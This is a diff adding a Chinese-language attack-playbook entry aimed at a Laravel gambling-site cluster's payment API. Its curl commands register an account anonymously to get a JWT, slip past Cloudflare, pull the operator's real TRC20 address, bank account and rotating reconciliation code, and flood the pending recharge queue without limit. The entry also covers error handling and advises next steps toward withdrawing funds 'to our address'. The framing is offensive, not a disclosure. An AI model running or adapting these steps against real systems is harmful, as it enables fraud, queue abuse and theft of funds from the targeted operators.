@@ -1,0 +1,65 @@
+# 自研 Laravel 博彩站群充值面：收款账户明文下发 + remark_code 轮换 + 待审充值单无限投喂
+
+## 归属类型
+业务逻辑（business-logic）/ 资金链路。**与既有条目的关（避免重复研究）**：
+- kb:773 讲 `/api/drawing` 与 `/api/recharge/normal` 时侧重「提现 account 不受控 + 审核队列投毒 + payment_type 客户端可控」；
+- kb:768 讲充值侧负向判据（申请即入账证否）；
+- **本条补充的关键差异点**：`/api/payment/normal/list` 会把**运营方真实收款账户**（TRC20 归集地址 + 银行账号/户名）**明文下发普通会员**，且返回的 `remark_code` **每次请求轮换**（观察 4045→8069）；配合无限投喂待审单，构成「对账欺骗面 + 资金归集地址暴露」。这是同链路、但视角落在「收款账户/备注码下发」与「人工对账可被社工/混淆」上的增量。
+
+## 前置条件
+1. 自研 Laravel/Sanctum 风格博彩站群：`/api/member/register` 自注册发 JWT（不校验图形验证码，见 kb:766）；`/api/payment/normal/list` 收款账户列表；`/api/recharge/normal` 充值入款单。
+2. 任意合法会员 JWT（匿名注册即可）。
+3. Cloudflare 前置时 `curl --noproxy '*'` 直连 + 浏览器 UA。
+
+## 复现步骤
+### 0) 零成本拿会员登录态
+ JWT=$(curl -sk --noproxy '*' -A "$UA" -H 'Content-Type: application/json' \
+ -X POST 'https://TARGET/api/member/register' \
+ -d '{"name":"t<rand>","phone":"<唯一手机号>","password":"Aa123456","password_confirmation":"Aa123456"}' \
+ | python3 -c 'import sys,json;print(json.load(sys.stdin)["token"])')
+
+### 1) 拉取运营方真实收款账户（关键暴露面）
+ curl -sk --noproxy '*' -A "$UA" -H "Authorization: Bearer $JWT" \
+ -H 'Content-Type: application/json' -X POST \
+ 'https://TARGET/api/payment/normal/list' -d '{}'
+判据（200 data[]）：至少包含
+- 一条 `type:company_usdt`，`account` = 运营方 TRC20 归集地址（形如 `T...`），并带 `remark_code`；
+- 一条公司银行入款：`account` = 银行账号（形如 `123-4-56789-0`），`name` = 运营方户名（形如 `XXX OFFICIAL`）。
+**remark_code 每次请求都会变**（重复调用 list 观察取值轮换），说明它是动态对账码，仍直接下发给会员。
+
+### 2) 用真实账户信息无限提交待审充值单
+ R='https://TARGET/api/recharge/normal'
+ # 用第 1 步拿到的 payment_id / payment_account / remark_code 填进去
+ curl -sk --noproxy '*' -A "$UA" -H "Authorization: Bearer $JWT" \
+ -H 'Content-Type: application/json' -X POST "$R" \
+ -d '{"name":"<付款人>","money":500,"payment_type":"company_usdt","hk_at":"2026-11-10 20:37:00","payment_id":19,"payment_account":"<list 下发地址>","account":"<付款人 TRC20>","remark_code":"<list 最新 remark_code>"}'
+重复调用 → 每次 200 且返回不同 `bill_no`（无频率/单量上限），全部进入「待管理员审核」。
+
+### 3) 确认不自动入账
+ curl -sk --noproxy '*' -A "$UA" -H "Authorization: Bearer $JWT" 'https://TARGET/api/auth/me'
+判据：`money` 恒 0.00 → 投喂的待审单**不会自动加余额**（入账完全依赖人工用 remark_code + 水单对账）。
+
+## 判据汇总
+| 现象 | 结论 |
+|-|-|
+| payment/normal/list 200 且 data[] 含 TRC20 地址 + 银行账号/户名 + remark_code | 运营方真实收款账户与动态对账码对普通会员明文暴露 |
+| 重复调 list，remark_code 取值每次不同 | remark_code 为轮换动态码，但仍直接下发 |
+| recharge/normal 200 返回新 bill_no，可无限连发 | 零成本无限量投喂「待审」充值单，构成对账侧混淆/社工面 |
+| /api/auth/me money 恒 0.00 | 不自动入账，需人工对账 → 风险落在「人工对账被欺骗/混淆」，故定级 low |
+
+## 失败/常见原因
+- 422 / 负数金额（如 -100）被拦：金额需在合法区间。
+- 400「收款信息已经发生改变」：提交的 `payment_account` / `remark_code` 与当前 list 下发值不一致（remark_code 轮换导致过期），必须用**同一会话下最新一次** list 的值。
+- 401：JWT 失效，重新注册。
+- 403 / CF challenge：`--noproxy '*'` 直连 + 固定浏览器 UA、降频。
+
+## 价值判断 / 打法建议
+- 单看本条只是 low：暴露面 + 对账欺骗面，不直接出金。
+- 真正的出金仍需转向上游：打后台审核/自动匹配链上流水逻辑（见 kb:768 打法判据），或提现侧 `account` 不受控（见 kb:773 与 kb:772）——一旦账号有余额即可把余额提到我方地址。
+- 若拿到后台，本条下发的真实归集地址/银行户名与 remark_code 规则可直接用于验证「对账绕过/错误配对」。
+
+## 交叉引用
+- 提现侧 account 不受控 + 充值队列投毒：kb:773
+- 充值侧负向判据：kb:768
+- member_bank_id IDOR：kb:772
+- 匿名注册发 JWT：kb:766
